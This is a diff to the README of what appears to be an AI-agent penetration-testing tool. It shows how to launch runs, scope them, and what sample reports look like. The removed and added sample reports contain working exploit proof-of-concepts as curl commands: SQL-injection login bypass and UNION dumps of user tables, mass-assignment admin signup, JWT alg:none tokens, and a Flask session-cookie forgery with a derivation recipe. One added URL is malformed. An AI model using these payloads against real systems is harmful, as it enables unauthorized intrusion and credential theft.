@@ -111,15 +111,18 @@ scripts/30-deploy.sh             # build images, load, deploy loop (= 30-deploy.
 
 Run a task:  
 ```bash
-scripts/run-task.sh "I acquired authorisation for a Web Application Penetration testing against https://demo.owasp-juice.shop/#/. This is a new instance of juice shop, do not rely on information gathered during your training as this contains new vulnerabilities. Produce a professional report, every finding should have these sections: name, severity, description, poc (with detailed, reproducible commands), remediation. Do not stop until you find at least 7 confirmed vulnerabilities"
+scripts/run-task.sh "I acquired authorisation for a Web Application Penetration testing against https://<your-target-here>.Your goal is to breach it."  
 ```  
 
-To confine a run to an authorized scope, pass `--scope` (space or comma separated hosts,
-`*.wildcards`, IPs or CIDRs); every tool is then restricted to it. With no scope, the only bound is
-loop's external-only rule.  
-```bash
-scripts/run-task.sh --scope "demo.owasp-juice.shop *.owasp-juice.shop" "<goal>"
-```  
+
+> [!TIP]  
+> To confine a run to an authorized scope, pass `--scope` (space or comma separated hosts, `*.wildcards`, IPs or CIDRs);   
+> every tool is then restricted to it. With no scope, the only bound is loop's external-only rule.   
+> for example:    
+>```bash
+>scripts/run-task.sh --scope "demo.owasp-juice.shop *.owasp-juice.shop" "<goal>"
+>```  
+
 
 Port forward kagent UI and observe progress:  
 ```bash
@@ -149,88 +152,104 @@ you never have to wait for, or page through, the full report just to see what's 
 Report example (cropped), obtained from the `/api/tasks/$TID/report` API (append `?format=json`
 for the same report as structured JSON):  
 ```txt
-### [CRITICAL] SQL Injection Authentication Bypass on /rest/user/login  (unverified, evidence grounded)
-Assets: endpoint:POST /rest/user/login, host:demo.owasp-juice.shop
+### [CRITICAL] Weak hardcoded Flask SECRET_KEY allows unauthenticated session-cookie forgery (admin impersonation)  (confirmed, evidence grounded)
+Assets: endpoint:https://demo-target.red.io/admin, application:aegis-enterprise, host:demo-target.red.io
 
-Authentication bypass via SQL injection in the email field of POST /rest/user/login. Payload `' OR 1=1--` (and `admin@juice-sh.op'--`) in the JSON `email`   
-field causes the login query to match the first user (id 1, admin@juice-sh.op) and returns a valid signed admin JWT, granting full administrative access   without valid credentials.  
-PoC: `curl -s -X POST https://demo.owasp-juice.shop/rest/user/login -H 'Content-Type: application/json' -d '{"email":"'\\'' OR 1=1--","password":"x"}'`   returns authentication.token and umail admin@juice-sh.op.  
-The returned JWT also discloses the admin password hash. Remediation: use parameterized/ORM queries (Sequelize bind parameters) for authentication lookups; never concatenate user input into SQL; add generic error handling so distinct DB errors are not leaked.
+**Impact**
 
-Evidence (2/2 grounded in recorded tool output):
-> "body": "{\"authentication\":{\"token\":\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3Ai
-> "umail\":\"admin@juice-sh.op\"}}
+Complete authentication bypass and privilege escalation to administrator. Anyone who knows the SECRET_KEY (leaked via path traversal, or guessable) can forge a session cookie for {"role":"admin","uid":1,"username":"admin"} with no credentials and access all authenticated/privileged functionality: the /admin privileged console, /api/users (full user directory incl. accounts and roles), /api/config (tenant configuration), plus any role-gated feature added later. A low-privilege analyst can escalate to admin without logging in. Effect persists across users and cannot be blocked by rate-limiting or credential policy.
 
-### [CRITICAL] UNION-based SQL Injection in product search (q parameter) — full database read  (unverified, evidence grounded)
-Assets: host:demo.owasp-juice.shop
+**Verification: confirmed**
 
-The `q` parameter of GET /rest/products/search is concatenated into a SQLite query without sanitization. A crafted payload breaks out of the query and a   UNION SELECT dumps the entire Users table (all 33 emails and MD5 password hashes), and the same technique can read any table. An error-based confirmation   leaks the DB engine: payload `qwerty'))UNION SELECT 1,...,9--` yields HTTP 500 "SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same   number of result columns". Remediation: use parameterized queries / prepared statements for the search, validate the `q` parameter, disable verbose SQLite  
-errors in production, and re-hash stored passwords with a slow algorithm (bcrypt/argon2).  
-\n\nReproduction:\ncurl -s 'https://demo.owasp-juice.shop/rest/products/search?q=qwerty%27%29%29UNION%20SELECT%20id,email,password,4,5,6,7,8,9,10%20FROM%20Users--'
+Reproduced cookie forgery with the leaked key and ruled out benign explanations, comparing responses that differ ONLY in the session cookie. (A) A fresh admin cookie I minted offline (payload {"role":"admin","uid":1,"username":"admin"}, current timestamp, no credentials) -> GET /admin HTTP 200 rendering "Signed-in identity: admin" / "Effective role: admin" / "Privileged console", and GET /api/users HTTP 200 returning the full account directory ("admin@aegis.example", "j.smith@aegis.example", m.chen). (B) The SAME cookie with one character of the signature corrupted -> GET /admin HTTP 302 with "location": "/login". (C) No cookie -> GET /admin HTTP 302 "/login" and GET /api/users HTTP 401 "authentication_required". Because the forged cookie succeeds while an identical-shape cookie with a broken signature and the no-cookie baseline are both denied, catch-all-200, caching, and non-enforcement of the HMAC are excluded; the identity is read from the client-side cookie contents, so the 200 is a genuine admin-privilege escalation. The key was disclosed as the app's hardcoded secret in the running source /app/app.py via the /documents traversal (facts fact_7a5f1f7831 / fact_fd98d22c9a), and the derivation is correct (HMAC-SHA1(key,SHA1-salt "cookie-session") then HMAC-SHA1 over "payload.timestamp"), reproduced against the server's own issued cookies.
 
-Evidence (4/4 grounded in recorded tool output):
-> SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns
-> {"status":"success","data":[{"id":1,"name":"admin@juice-sh.op","description":"0192023a7bbd73250516f069df18b500"
-> {"id":2,"name":"jim@juice-sh.op","description":"8b8c039f78b8e5601b3c28ae5e85a370"
-> {"id":5,"name":"ciso@juice-sh.op","description":"861917d5fa5f1172f931dc700d81a8fb"
+> Signed-in identity: admin
+> Effective role: admin
+> Privileged console
+> authentication_required
+> "location": "/login"
+> admin@aegis.example
+> j.smith@aegis.example
 
-### [CRITICAL] Privilege escalation via mass assignment on POST /api/Users/ (role=admin)  (unverified, evidence grounded)
-Assets: user:massassign-admin-try, endpoint:POST /api/Users/
+**Description**
 
-Name: Privilege escalation via mass assignment on user registration (role=admin).
+The Aegis Enterprise Flask app signs its session cookie with the hardcoded, guessable/leaked key "aegis-dev-secret-do-not-use". Because Flask stores identity client-side ("role","uid","username") in a session cookie protected only by this key's HMAC, anyone who knows the key can mint a valid cookie claiming to be any user — including the admin — WITHOUT any credentials. The key was disclosed by the /documents path-traversal flaw reading the running source /app/app.py; the leaked line is: app.secret_key = "aegis-dev-secret-do-not-use". We reproduced the server's own signature to prove the key and derivation are correct, then forged an admin cookie and reached /admin and /api/users with HTTP 200.
 
-Description: The POST /api/Users/ registration endpoint binds the entire client-supplied JSON object to the new User model without an allow-list  
-(Sequelize mass-assignment). Supplying "role":"admin" (an admin-only attribute) causes the server to create a fully privileged admin account.  
-The resulting account's JWT claims "role":"admin" and is authorized against admin-only endpoints such as GET /api/Users/  
-(which returns the whole user directory incl. deluxeTokens). Any anonymous visitor can therefore self-register as a global administrator, fully compromising the application.
+Impact: total authentication bypass and privilege escalation. An attacker with no account (or a low-privilege analyst) can forge {"role":"admin","uid":1,"username":"admin"} and act as the administrator across every identity-gated route (/admin privileged console, /api/users full user directory, /api/config tenant configuration, and any future role-gated function). This is distinct from the SQLi auth bypass: it needs no injection and no credentials at all — only the disclosed secret key — and persists until the key is rotated.
 
-PoC (reproducible):
-1) Create a privileged account:
-curl -s -X POST https://demo.owasp-juice.shop/api/Users/ -H 'Content-Type: application/json' \
-  -d '{"email":"massassign-admin-try@testmail.example.com","password":"MassAssign123!","passwordRepeat":"MassAssign123!","role":"admin"}'
-Response: HTTP/1.1 201 Created, Location: /api/Users/41
-  {"status":"success","data":{"username":"","deluxeToken":"","lastLoginIp":"0.0.0.0","profileImage":"/assets/public/images/uploads/defaultAdmin.png","isActive":true,"id":41,"email":"massassign-admin-try@testmail.example.com","role":"admin",...}}
+Controls run: (1) Cookie signing reproduced offline against the server's own issued cookie (byte-identical signature) to confirm the key is correct and not a stale copy. (2) A same-payload cookie with a deliberately corrupt signature returns 302->/login, proving the HMAC check is enforced (the 200 is not a catch-all). No valid account/value is required; the forged cookie itself is the proof.
 
-2) Log in to obtain the admin JWT:
-curl -s -X POST https://demo.owasp-juice.shop/rest/user/login -H 'Content-Type: application/json' \
-  -d '{"email":"massassign-admin-try@testmail.example.com","password":"MassAssign123!"}'
-The returned token's payload decodes to {"data":{...,"role":"admin",...},"bid":14}.
+Verified: /admin -> HTTP 200 rendering "Signed-in identity: admin" / "Effective role: admin"; /api/users -> HTTP 200 with the full 3-account directory.
 
-3) Prove admin access to an admin-only resource:
-curl -s https://demo.owasp-juice.shop/api/Users/ -H 'Authorization: Bearer <token-from-step-2>'
-Response: HTTP/1.1 200 OK returning every user record (id, email, role, deluxeToken, ...).
+**PoC**
 
-Remediation: Never bind the raw request body to the persistence model. Explicitly allow-list the fields accepted at registration (email, password, passwordRepeat only)  
-and set role/profileImage/isActive server-side. Enforce a server-side authorization check that only an existing admin may assign elevated roles, and  
-validate/ignore any client-supplied role. Use DTO/whitelist (e.g. Sequelize `fields:` option) so unexpected properties are dropped.
 
-Evidence (3/3 grounded in recorded tool output):
-> "role":"admin"
-> "id":41,"email":"massassign-admin-try@testmail.example.com","role":"admin"
-> "profileImage":"/assets/public/images/uploads/defaultAdmin.png"
+The SECRET_KEY is disclosed by the path traversal: GET /documents?name=/app/app.py (with any valid session, e.g. analyst j.smith/Welcome123) returns source containing: app.secret_key = "aegis-dev-secret-do-not-use".
 
-### [CRITICAL] JWT alg:none signature bypass (CONFIRMED)  (unverified, evidence grounded)
-Assets: endpoint:GET /api/Users, host:demo.owasp-juice.shop
+Forge an admin cookie offline (no credentials):
+1. Flask/itsdangerous signing key = HMAC-SHA1(key=b"aegis-dev-secret-do-not-use", msg=b"cookie-session").
+2. payload = base64url-no-pad('{"role":"admin","uid":1,"username":"admin"}')
+3. ts = base64url-no-pad(4-byte big-endian unix time)
+4. sig = base64url-no-pad(HMAC-SHA1(derived_key, payload + "." + ts))
+5. cookie = payload + "." + ts + "." + sig
+Example forged admin cookie used: session=eyJyb2xlIjoiYWRtaW4iLCJ1aWQiOjEsInVzZXJuYW1lIjoiYWRtaW4ifQ.ayVHPA.zaPjP4H3Y647oAu8ZL2y4EleFTQ
 
-finding_d2fe0da7ff CONFIRMED. The JWT verification accepts an unsigned "alg":"none" token, granting access to protected endpoints.  
-PoC: curl -s https://demo.owasp-juice.shop/api/Users -H 'Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.  eyJkYXRhIjp7ImlkIjoxLCJlbWFpbCI6ImFkbWluQGp1aWNlLXNoLm9wIiwicm9sZSI6ImFkbWluIn19.' returns 200 + full user list; no token returns 401. Remediation: enforce an RS256-only algorithm allow-list and reject tokens with alg none or missing signatures.
+Re-test with curl (use a fresh timestamp):
+curl -i -s -b 'session=eyJyb2xlIjoiYWRtaW4iLCJ1aWQiOjEsInVzZXJuYW1lIjoiYWRtaW4ifQ.ayVHPA.zaPjP4H3Y647oAu8ZL2y4EleFTQ' https://demo-target.red.io/admin
+# -> HTTP/2 200, body contains: Signed-in identity: admin / Effective role: admin
+curl -i -s -b 'session=eyJyb2xlIjoiYWRtaW4iLCJ1aWQiOjEsInVzZXJuYW1lIjoiYWRtaW4ifQ.ayVHPA.zaPjP4H3Y647oAu8ZL2y4EleFTQ' https://demo-target.red.ioapi/users
+# -> HTTP/2 200, {"users":[{"email":"admin@aegis.example",...}]}
+Control: same cookie with a corrupt signature returns 302 Location: /login.
 
-Evidence (4/4 grounded in recorded tool output):
-> eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0
-> "email":"admin@juice-sh.op","role":"admin"
-> "status":"success","data":[{"id":1,"username":""
-> UnauthorizedError: No Authorization header was found
 
-### [CRITICAL] UNION-based SQL injection in product search (CONFIRMED)  (unverified, evidence grounded)
-Assets: host:demo.owasp-juice.shop
+**Remediation**
 
-finding_e5fdb2593b CONFIRMED. Product search is UNION-injectable, allowing exfiltration of the entire Users table. PoC: curl -s 'https://demo.owasp-juice.shop/rest/products/search?q=qwerty%27%29%29UNION%20SELECT%201,email,3,4,5,6,7,8,9,10%20FROM%20Users--'. Returns all user emails. Remediation: parameterize the search query and never interpolate the q parameter into SQL.
+Rotate the Flask SECRET_KEY immediately and replace the hardcoded value with a strong, randomly generated secret (e.g. 32+ bytes from os.urandom / secrets.token_hex) supplied at runtime via environment/secret manager; never commit it in source. Also fix the /documents path traversal that leaked it (reject '..', absolute paths and symlinks; use a whitelist/realpath containment check). Additionally, avoid trusting client-side session data for authorization: re-check role/identity server-side from the datastore, and consider server-side sessions. Add SECRET_KEY rotation/invalidation so previously forged cookies stop working.
 
-Evidence (3/3 grounded in recorded tool output):
-> "name":"CASEUSER_zz9917@example.com"
-> "name":"admin@juice-sh.op"
-> "name":"jim@juice-sh.op"
+
+### [CRITICAL] SQL injection in /search 'q' parameter — boolean oracle and UNION-based data exfiltration (full users table incl. cleartext credentials)  (confirmed, evidence grounded)
+Assets: endpoint:https://demo-target.red.io/search, host:demo-target.red.io
+
+**Impact**
+
+Any authenticated user (e.g. low-privilege analyst j.smith) can read the entire database. This includes the users table with plaintext passwords for every account including the admin/AegisAdmin2025! credential, enabling full privilege escalation to the admin role and complete compromise of the application and its data. The same primitive allows reading or (in SQLite) potentially modifying any table in /app/data/aegis.db.
+
+**Verification: confirmed**
+
+Reproduced SQL injection in /search?q= with a valid low-privilege analyst session (fresh POST /login j.smith:Welcome123). Boolean oracle: q=' OR '1'='1 returned all 4 customer rows (101-104, 3195 bytes) while q=' AND '1'='2 returned 0 rows (2788 bytes) — the two inputs differ only in the boolean literal. Negative control q=zzznomatch99 (benign non-matching string) also returned 0 rows, identical to the false case, so the difference is driven by SQL evaluation and not by substring matching or a generic-empty-page explanation. UNION exfiltration: q=' UNION SELECT id,username,password,role FROM users-- - returned the cleartext users table (admin/AegisAdmin2025!, j.smith/Welcome123, m.chen/Spring2025) as extra rows. Second UNION control q=' UNION SELECT 1,'UNIONPROBE1234','b','c'-- - returned a single attacker-chosen marker row (id 1 / UNIONPROBE1234), proving the injected rows are produced by the SQL I supplied rather than being cached/canned content. Benign explanations (input validation, WAF, substring match, canned data) are all ruled out.
+
+> <td>1</td><td>admin</td><td>AegisAdmin2025!</td><td>admin</td>
+> <td>2</td><td>j.smith</td><td>Welcome123</td><td>analyst</td>
+> <td>3</td><td>m.chen</td><td>Spring2025</td><td>support</td>
+> <td>1</td><td>UNIONPROBE1234</td><td>b</td><td>c</td>
+> value="' OR '1'='1"
+> value="' AND '1'='2"
+
+**Description**
+
+The authenticated global-search endpoint builds its SQL by string interpolation instead of parameter binding: sql="SELECT id,name,company,email FROM customers WHERE name LIKE '%%%s%%' OR company LIKE '%%%s%%'" % (q,q) (verbatim from the leaked /app/app.py). The q parameter is therefore injectable. A boolean pair proves SQL evaluation (all rows vs zero rows, inputs differing only in the boolean expression), and a UNION SELECT returns arbitrary rows from any table. Injection requires only a valid low-privilege session (analyst j.smith), which any user can obtain.
+
+**PoC**
+
+1) Authenticate: curl -i -X POST https://demo-target.red.io/login -H 'Content-Type: application/x-www-form-urlencoded' --data 'username=j.smith&password=Welcome123'  (capture the session= cookie from Set-Cookie).
+2) Boolean true: curl -s -b 'session=<cookie>' 'https://demo-target.red.io/search?q=%27%20OR%20%271%27%3D%271'  -> returns all 4 customer rows (HTTP 200, ~3195 bytes).
+3) Boolean false: curl -s -b 'session=<cookie>' 'https://demo-target.red.io/search?q=%27%20AND%20%271%27%3D%272'  -> returns 0 rows (HTTP 200, ~2788 bytes).
+4) UNION dump of the users table (4 columns match): curl -s -b 'session=<cookie>' 'https://demo-target.red.io/search?q=%27%20UNION%20SELECT%20id,username,password,role%20FROM%20users--%20-'  -> the results table shows admin/AegisAdmin2025!, j.smith/Welcome123, m.chen/Spring2025.
+Controls: baseline q=Northwind returns only row 101; /customers?q=' OR '1'='1 and /tickets?owner=' are unaffected (no injection); /customer?id=' returns 404 (parameterized, not injectable).
+
+
+**Remediation**
+
+Use parameterized queries / bound placeholders instead of string interpolation: con.execute("SELECT id,name,company,email FROM customers WHERE name LIKE ? OR company LIKE ?", ('%'+q+'%','%'+q+'%')). The same fix must be applied to the login query (already separately reported). Additionally, do not echo raw database errors to the client, and store passwords with a salted hash rather than plaintext.
+
+**Evidence** (3/3 grounded in recorded tool output):
+> <th>ID</th><th>Customer</th><th>Company</th><th>Email</th></tr><tr><td>101</td><td>Northwind Logistics</td><td>Northwind Group</td><td>ops@northwind.example</td></tr><tr><td>102</td><td>BluePeak Health</td><td>BluePeak Holdings</td><td>finance@bluepeak.example</td></tr><tr><td>103</td><td>Cedar & Stone</td><td>Cedar Stone Ltd</td><td>ap@cedarstone.example</td></tr><tr><td>104</td><td>Orion Manufacturing</td><td>Orion Industries</td><td>billing@orion.example</td></tr>
+> <tr><td>1</td><td>admin</td><td>AegisAdmin2025!</td><td>admin</td></tr><tr><td>2</td><td>j.smith</td><td>Welcome123</td><td>analyst</td></tr><tr><td>3</td><td>m.chen</td><td>Spring2025</td><td>support</td></tr>
+> id,name,company,email FROM customers WHERE name LIKE '%%%s%%' OR company LIKE '%%%s%%'"
+
+
 ```  
+
 
 
 
